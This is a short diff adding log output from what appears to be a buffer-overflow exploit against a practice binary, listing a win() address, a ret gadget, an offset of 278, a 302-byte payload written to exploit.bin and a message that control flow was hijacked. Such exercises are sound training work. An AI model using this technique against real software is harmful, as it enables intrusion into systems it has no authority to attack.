@@ -1,0 +1,7 @@
+win          = 0x4011b6
+ret gadget   = 0x40101a
+offset       = 278
+payload      = 302 bytes
+wrote exploit.bin (304 bytes)
+frame ok: len=302 first=4141
+[+] control flow hijacked: win() reached
